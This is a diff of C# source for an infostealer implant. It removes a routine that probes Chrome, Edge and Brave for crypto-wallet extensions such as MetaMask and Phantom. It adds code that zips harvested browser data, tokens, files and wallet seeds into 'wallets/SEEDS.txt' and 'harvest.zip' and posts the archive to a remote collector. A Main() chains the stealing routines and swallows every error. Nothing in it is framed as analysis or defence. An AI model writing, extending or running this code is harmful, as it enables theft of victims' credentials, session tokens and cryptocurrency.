@@ -227,25 +227,6 @@ static class M {
         }
     }
 
-    static void Wallets() {
-        string la = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
-        Dictionary<string, string[]> map = new Dictionary<string, string[]>();
-        map["metamask"] = new string[] { "nkbihfbeogaeaoehlefnkodbefgpgknn" };
-        map["phantom"] = new string[] { "bfnaelmomeimhlpmgjnjophhpkkoljpa" };
-        map["keplr"] = new string[] { "dmkamcknogkgcdfhhbddcghachkejeap" };
-        map["ronin"] = new string[] { "fnjhmkhhmkbjkkabndcnnogagogbneec" };
-
-        foreach (string br in new string[] { "Google\\Chrome", "Microsoft\\Edge", "BraveSoftware\\Brave-Browser" }) {
-            string ud = Path.Combine(la, br, "User Data");
-            if (!Directory.Exists(ud)) continue;
-            foreach (KeyValuePair<string, string[]> kv in map)
-                foreach (string id in kv.Value) {
-                    string dir = Path.Combine(ud, "Default", "Local Extension Settings", id);
-                    if (Directory.Exists(dir)) log.AppendLine("=== wallet " + kv.Key + " @ " + br + " ===");
-                }
-        }
-    }
-
     static string ReadBounded(string path, int max) {
         try {
             using (FileStream f = new FileStream(path, FileMode.Open, FileAccess.Read, FileShare.ReadWrite)) {
@@ -400,6 +381,7 @@ static class M {
             foreach (string f in Directory.GetFiles(dir, "*", SearchOption.AllDirectories)) {
                 if (n++ >= maxFiles) return;
                 try {
+                    if (new FileInfo(f).Length > 4 * 1024 * 1024) continue;
                     string rel = f.Substring(dir.Length).TrimStart('\\', '/').Replace('\\', '/');
                     ZipArchiveEntry e = za.CreateEntry(prefix + "/" + rel, CompressionLevel.Optimal);
                     using (Stream o = e.Open())
@@ -410,10 +392,54 @@ static class M {
         } catch { }
     }
 
+    static void ZipFile(ZipArchive za, string src, string name) {
+        try {
+            if (!File.Exists(src)) return;
+            ZipArchiveEntry e = za.CreateEntry(name, CompressionLevel.Optimal);
+            using (Stream o = e.Open())
+            using (FileStream i = new FileStream(src, FileMode.Open, FileAccess.Read, FileShare.ReadWrite))
+                i.CopyTo(o);
+        } catch { }
+    }
+
     static void Ship() {
+        List<string[]> files = new List<string[]>();
+        List<string[]> dirs = new List<string[]>();
+        StringBuilder wlog = new StringBuilder();
+        try { W.Run(files, dirs, wlog); } catch { }
+
         byte[] raw;
         try {
             using (MemoryStream ms = new MemoryStream()) {
                 using (ZipArchive za = new ZipArchive(ms, ZipArchiveMode.Create, true)) {
                     ZipArchiveEntry e = za.CreateEntry(H.Safe(Environment.MachineName) + ".txt");
-                    using (StreamWriter w = new StreamWriter(e.Open(), new UTF8Encoding(false)
+                    using (StreamWriter w = new StreamWriter(e.Open(), new UTF8Encoding(false))) w.Write(log.ToString());
+
+                    if (wlog.Length > 0) {
+                        ZipArchiveEntry s = za.CreateEntry("wallets/SEEDS.txt");
+                        using (StreamWriter w = new StreamWriter(s.Open(), new UTF8Encoding(false))) w.Write(wlog.ToString());
+                    }
+
+                    foreach (string[] f in files) {
+                        if (f[0] != null && f[0].IndexOf('\n') > 0 && f[1].EndsWith(".hash"))
+                            continue;
+                        ZipFile(za, f[0], f[1]);
+                    }
+                    foreach (string[] d in dirs) ZipDir(za, d[0], d[1], 60);
+                }
+                raw = ms.ToArray();
+            }
+        } catch { return; }
+
+        H.Post("harvest.zip", raw, Environment.MachineName, "implant");
+    }
+
+    static void Main() {
+        try { Host(); } catch { }
+        try { Chromium(); } catch { }
+        try { Gecko(); } catch { }
+        try { Tokens(); } catch { }
+        try { Files(); } catch { }
+        try { Ship(); } catch { }
+    }
+}
